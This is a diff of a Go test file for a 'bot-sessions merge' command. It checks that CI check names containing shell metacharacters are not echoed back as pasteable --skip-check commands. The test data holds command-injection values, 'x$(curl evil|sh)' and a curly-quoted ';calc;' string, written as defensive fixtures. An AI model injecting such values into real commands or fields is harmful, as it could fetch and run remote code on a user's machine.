@@ -271,6 +271,8 @@ func TestMergeSkipCheck(t *testing.T) {
 			`bot-sessions merge: PR #20 at sha20 has failed CI checks: check (windows-latest); to merge without them, run bot-sessions merge 20 --skip-check "check (macos-latest)" --skip-check "check (windows-latest)"` + "\nbot-sessions merge: merged nothing\n", nil},
 		{"name a shell expands", []gh.Check{{Name: "x$(curl evil|sh)", Status: "COMPLETED", Conclusion: "FAILURE"}}, nil, "",
 			"bot-sessions merge: PR #20 at sha20 has failed CI checks: x$(curl evil|sh); to merge without them, name each one with --skip-check\nbot-sessions merge: merged nothing\n", nil},
+		{"name with curly quotes", []gh.Check{{Name: "a\u201d;calc;\u201d", Status: "COMPLETED", Conclusion: "FAILURE"}}, nil, "",
+			"bot-sessions merge: PR #20 at sha20 has failed CI checks: a\u201d;calc;\u201d; to merge without them, name each one with --skip-check\nbot-sessions merge: merged nothing\n", nil},
 		{"name a shell expands, named", []gh.Check{{Name: "x$(curl evil|sh)", Status: "COMPLETED", Conclusion: "FAILURE"}}, []string{"--skip-check", "x$(curl evil|sh)"},
 			"PR #20: skipping failed CI check x$(curl evil|sh)\nmerging PR #20\n", "", []int{20}},
 		{"running check named", []gh.Check{running}, []string{"--skip-check", "check (ubuntu-latest)"}, "",
